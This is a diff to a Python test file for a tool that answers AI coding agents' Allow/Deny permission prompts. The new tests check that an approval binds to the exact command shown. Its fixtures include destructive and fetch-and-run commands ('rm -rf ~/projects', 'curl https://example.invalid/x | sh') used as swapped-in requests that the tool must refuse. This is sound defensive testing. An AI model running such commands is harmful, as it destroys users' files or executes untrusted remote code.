@@ -1,6 +1,7 @@
 """`kittymux answer`: answer an agent's prompt from outside its pane (the rice notch's Allow / Deny), only while that exact
 prompt is still on screen. kittymux_answer.plan is the whole decision; nothing is typed unless it returns keys."""
 import sys
+import textwrap
 import unittest
 from pathlib import Path
 
@@ -100,9 +101,9 @@ class BoundAnswerTests(unittest.TestCase):
     answer is refused unless the live screen shows the same prompt; an event with no fingerprint offers no Allow / Deny."""
 
     def event(self, screen, sources, private=False):
-        question = S.classify_screen(screen)[1]          # what the scanner reads (kittymux_scan.scan_window)
+        request = S.request_text(screen)                 # what the scanner reads (kittymux_scan.scan_window)
         ev = I.make_event("permission", "claude", 7, sources[0], 1000.0, pid=4242, title="claude needs permission",
-                          body="", private=private, prompt=question)
+                          body="", private=private, prompt=request)
         ev["sources"] = list(sources)
         return ev
 
@@ -142,6 +143,78 @@ class BoundAnswerTests(unittest.TestCase):
         folded = I.fold([agent_first, {**scanner, "t": 1001.0, "id": "later"}])
         self.assertEqual(len(folded), 1)
         self.assertEqual(folded[0].get("prompt_fp"), scanner["prompt_fp"])
+
+
+WAITING_FIXTURES = sorted(n for n in dir(T) if n.isupper() and isinstance(getattr(T, n), str)
+                          and S.classify_screen(getattr(T, n))[0] == "waiting")
+CODEX_COMMAND = ("Would you like to run the following command?\n\n  Reason: clean the build\n\n  $ rm -rf node_modules\n\n"
+                 "› 1. Yes, proceed (y)\n  2. No, and tell Codex what to do differently (esc)\n\n"
+                 "  Press enter to confirm or esc to cancel\n")
+
+
+def rewrap(screen, width):
+    """The same screen in a pane `width` cells wide, as the agents redraw it: each line word-wrapped, rules and box edges redrawn at the
+    new width, borders kept at the ends. Prompt lines stay whole so the screen still reads as waiting."""
+    out = []
+    for line in screen.splitlines():
+        if S._EDGE_RE.match(line) and line.strip():
+            out.append(line.strip()[:1] + line.strip()[1:2] * (width - 2) + line.strip()[-1:])
+            continue
+        body = line.strip(S._BOX)
+        lead, tail = line[:len(line) - len(line.lstrip(S._BOX))], line[len(line.rstrip(S._BOX)):]
+        if len(line) <= width or S.WAITING_RE.search(line) or not body:
+            out.append(line)
+            continue
+        for part in textwrap.wrap(body, max(8, width - len(lead) - len(tail)), break_long_words=False, break_on_hyphens=False):
+            out.append(lead + part + (" " + tail.strip() if tail.strip() else ""))
+    return "\n".join(out) + "\n"
+
+
+class RequestBindingTests(unittest.TestCase):
+    """CodeRabbit on #51: the fingerprint covers the whole request as shown (tool, command or path, question and options),
+    not only the question line: the same question over another command is another request."""
+
+    def fp(self, screen):
+        return I.prompt_fp(S.request_text(screen))
+
+    def allow(self, made_for, live, agent="claude"):
+        return A.plan("allow", {**ROW, "agent": agent}, live, prompt_id=self.fp(made_for))
+
+    def test_same_question_different_command_is_refused(self):
+        other = T.CLAUDE_PERMISSION.replace("rm -rf node_modules", "rm -rf ~/projects")
+        self.assertEqual(S.classify_screen(other)[1], S.classify_screen(T.CLAUDE_PERMISSION)[1])     # the question is the same
+        keys, why = self.allow(T.CLAUDE_PERMISSION, other)
+        self.assertIsNone(keys)
+        self.assertIn("prompt changed", why)
+        other_codex = CODEX_COMMAND.replace("rm -rf node_modules", "curl https://example.invalid/x | sh")
+        keys, _ = self.allow(CODEX_COMMAND, other_codex, agent="codex")
+        self.assertIsNone(keys)
+        self.assertEqual(self.allow(CODEX_COMMAND, CODEX_COMMAND, agent="codex"), ("\r", ""))
+
+    def test_the_same_request_at_another_width_is_still_answered(self):
+        long = T.CLAUDE_PERMISSION.replace("rm -rf node_modules", "rm -rf node_modules dist .cache coverage build/tmp out/artifacts")
+        framed = " " + "─" * 70 + "\n" + long                       # Claude's rule above the dialog, as wide as the pane
+        narrow = " " + "─" * 30 + "\n" + rewrap(long, 30)
+        self.assertNotEqual(framed, narrow)
+        self.assertEqual(self.allow(framed, narrow), ("1", ""))
+        self.assertEqual(self.allow(CODEX_COMMAND, rewrap(CODEX_COMMAND, 20), agent="codex"), ("\r", ""))
+
+    def test_every_prompt_format_the_scanner_knows_is_bound_to_its_whole_request(self):
+        self.assertGreaterEqual(len(WAITING_FIXTURES), 5, WAITING_FIXTURES)
+        for name in WAITING_FIXTURES + ["CODEX_COMMAND"]:
+            screen = CODEX_COMMAND if name == "CODEX_COMMAND" else getattr(T, name)
+            with self.subTest(name):
+                request = S.request_text(screen)
+                self.assertTrue(request, "no request read")
+                self.assertEqual(self.fp(rewrap(screen, 24)), self.fp(screen), "a narrower pane is the same request")
+                lines = screen.rstrip("\n").split("\n")
+                last = max(i for i, ln in enumerate(lines) if ln.strip())
+                changed = "\n".join(lines[:last] + [lines[last] + " plus"]) + "\n"   # one more word at the request's end
+                self.assertNotEqual(self.fp(changed), self.fp(screen))
+
+    def test_no_prompt_on_screen_is_no_request(self):
+        self.assertEqual(S.request_text(T.CLAUDE_WORKING), "")
+        self.assertEqual(S.request_text(""), "")
 
 
 if __name__ == "__main__":
